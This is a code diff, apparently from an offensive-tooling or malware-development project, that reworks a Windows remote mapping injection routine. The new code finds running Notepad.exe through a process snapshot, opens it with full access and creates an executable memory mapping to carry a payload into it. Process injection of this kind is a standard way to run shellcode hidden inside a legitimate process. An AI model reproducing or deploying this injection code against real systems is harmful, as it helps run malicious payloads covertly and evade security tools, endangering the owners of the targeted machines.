@@ -1,50 +1,81 @@
 #include "RemoteMappingInjection.h"
 
-BOOL CreateTargetProcess
+HANDLE
+FetchRemoteProcessHandle
 (
-	_In_ LPCWSTR TargetProcessPath,
-	_Out_ HANDLE* ProcessHandle
+	_In_ LPCWSTR TargetProcess
 )
 {
 
-	STARTUPINFOW si = { 0 };
-	PROCESS_INFORMATION pi = { 0 };
+	HANDLE			SnapHandle = NULL;
+	HANDLE			ProcessHandle = NULL;
+	PROCESSENTRY32W pe32 = { 0 };
 
-	RtlSecureZeroMemory(&si, sizeof(STARTUPINFOW));
-	RtlSecureZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
-	si.cb = sizeof(STARTUPINFOW);
+	pe32.dwSize = sizeof(pe32);
 
-	if (!CreateProcessW(TargetProcessPath, NULL, NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi))
+	if ((SnapHandle = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0)) == NULL)
 	{
-		WARN("Failed To Create Process: %ls", TargetProcessPath);
-		PRINT_ERROR("CreateProcessW");
-		return FALSE; // no point of continuing if we can't even create the process
+		PRINT_ERROR("CreateToolhelp32Snapshot");
+		return NULL;
 	}
 
-	INFO("[0x%p] Process Handle", pi.hProcess);
-	INFO("\t\t\t\\___ [%ld] ProcessId", pi.dwProcessId);
-	INFO("[0x%p] Thread Handle", pi.hThread);
-	INFO("\t\t\t\\___ [%ld] ThreadId", pi.dwThreadId);
+	if (!Process32FirstW(SnapHandle, &pe32))
+	{
+		PRINT_ERROR("Process32FirstW");
+		CloseHandle(SnapHandle);
+		return NULL;
+	}
 
-	*ProcessHandle = pi.hProcess;
+	do
+	{
+		if (_wcsicmp(pe32.szExeFile, TargetProcess) == 0)
+		{
 
-	return TRUE;
+			if ((ProcessHandle = OpenProcess(PROCESS_ALL_ACCESS, FALSE, pe32.th32ProcessID)) == NULL)
+			{
+				PRINT_ERROR("OpenProcess");
+				CloseHandle(SnapHandle);
+				return NULL;
+			}
+
+			CloseHandle(SnapHandle);
+
+			return (ProcessHandle != NULL) ? ProcessHandle : NULL;
+
+			break;
+		}
+
+	} while (Process32NextW(SnapHandle, &pe32));
+
+
+	if (SnapHandle != NULL && SnapHandle != INVALID_HANDLE_VALUE)
+		CloseHandle(SnapHandle);
+
+	return NULL;
 
 }
 
 BOOL RemoteMappingInjection
 (
-	_In_ HANDLE ProcessHandle,
 	_In_ PVOID Payload,
 	_In_ SIZE_T PayloadSize
 )
 {
 
 	BOOL	State			= TRUE;
+
+	HANDLE	ProcessHandle	= NULL;
 	HANDLE	FileHandle		= NULL;
 	HANDLE	ThreadHandle	= NULL;
+
 	PVOID	LocalAddress	= NULL;
 	PVOID	RemoteAddress	= NULL;
+
+	if ((ProcessHandle = FetchRemoteProcessHandle(L"Notepad.exe")) == NULL)
+	{
+		PRINT_ERROR("FetchRemoteProcessHandle");
+		return FALSE;
+	}
 
 	if (!(FileHandle = CreateFileMappingW(INVALID_HANDLE_VALUE, NULL, PAGE_EXECUTE_READWRITE, 0, PayloadSize, NULL)) || FileHandle == INVALID_HANDLE_VALUE)
 	{
@@ -91,10 +122,10 @@ BOOL RemoteMappingInjection
 
 _END_FUNC:
 
-	if (ProcessHandle != NULL)
+	if (ProcessHandle != NULL && ProcessHandle != INVALID_HANDLE_VALUE)
 		CloseHandle(ProcessHandle);
 
-	if (ThreadHandle != NULL)
+	if (ThreadHandle != NULL && ThreadHandle != INVALID_HANDLE_VALUE)
 		CloseHandle(ThreadHandle);
 
 	if (LocalAddress != NULL)
